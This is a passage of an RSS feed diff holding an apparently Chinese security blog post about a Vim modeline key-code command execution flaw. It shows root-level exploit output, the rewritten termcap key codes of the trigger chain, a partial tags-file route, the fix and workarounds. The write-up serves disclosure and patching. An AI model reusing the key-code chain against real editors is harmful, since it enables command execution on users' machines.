+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;$ cat /tmp/pwn_sb6_marker&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;uid=0(root) gid=0(root) groups=0(root)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;:set termcap&lt;/code&gt;  里四项都被改写：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;lt;:&amp;gt;         ^[[2;2R&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;lt;C-R&amp;gt;       ^[[3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;lt;C-L&amp;gt;       ;1R&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;lt;kEnter&amp;gt;    ^[[&amp;gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798490304784-0u5g7-fig4_1608_chain.png?v=2&#34; alt=&#34;1608 上的重新接链&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;tags-文件这条路只走了一半&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#tags-文件这条路只走了一半&#34;&gt;#&lt;/a&gt; tags 文件这条路只走了一半&lt;/h2&gt;
+&lt;p&gt;Corgea 那篇提到 tags 文件也能在 sandbox 里设键码。1608 上实测确实如此：带命令的 tags 条目， &lt;code&gt;:tag foo&lt;/code&gt;  之后  &lt;code&gt;set termcap&lt;/code&gt;  里能看到  &lt;code&gt;&amp;lt;:&amp;gt;&lt;/code&gt; 、 &lt;code&gt;&amp;lt;C-R&amp;gt;&lt;/code&gt; 、 &lt;code&gt;&amp;lt;C-L&amp;gt;&lt;/code&gt;  被改掉。但  &lt;code&gt;:tag&lt;/code&gt;  之后 Vim 不再发光标位置查询，DA2 应答也被 termresponse 逻辑吃掉，链停在「键码已设、没有触发」这一步，没走完。&lt;/p&gt;
+&lt;h2 id=&#34;修法&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#修法&#34;&gt;#&lt;/a&gt; 修法&lt;/h2&gt;
+&lt;p&gt;在  &lt;code&gt;set_option_value()&lt;/code&gt;  的 t_xx 分支补一个 sandbox 判断就行，或者让  &lt;code&gt;find_key_option()&lt;/code&gt;  之后统一走  &lt;code&gt;validate_opt_idx()&lt;/code&gt; 。在那之前：升级到 9.2.1608，或者  &lt;code&gt;set nomodeline&lt;/code&gt; ，或者用 gVim（gVim 不消费终端应答）。&lt;/p&gt;
+&lt;h2 id=&#34;附复现包&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#附复现包&#34;&gt;#&lt;/a&gt; 附：复现包&lt;/h2&gt;
+&lt;p&gt;harness、两版 PoC 文件、tags 文件和三次运行的原始日志打包，md5 是 f7f11f4b9ee53aed2cd7e8a101ab3d28。&lt;/p&gt;
+&lt;p&gt;参考：GHSA-f7c2-f595-5frh（&lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cDovL2dpdGh1Yi5jb20vdmltL3ZpbS9zZWN1cml0eS9hZHZpc29yaWVzL0dIU0EtZjdjMi1mNTk1LTVmcmglRUYlQkMlODklRTMlODAlODFjb21taXQ=&#34;&gt;github.com/vim/vim/security/advisories/GHSA-f7c2-f595-5frh）、commit&lt;/span&gt; d94aed75ce6b（patch 9.2.1608）、Corgea 12 月 28 日的文章（&lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cDovL2NvcmdlYS5jb20vcmVzZWFyY2gvdmltLW1vZGVsaW5lLWtleS1jb2RlLWNvbW1hbmQtZXhlY3V0aW9uLWN2ZS0yMDI2LTE2MDU5MS1kZWNlbWJlci0yMDI2JUVGJUJDJTg5JUUzJTgwJTgy&#34;&gt;corgea.com/research/vim-modeline-key-code-command-execution-cve-2026-160591-december-2026）。&lt;/span&gt;&lt;/p&gt;
+ ]]></description>
+        </item>
+    </channel>
+</rss>
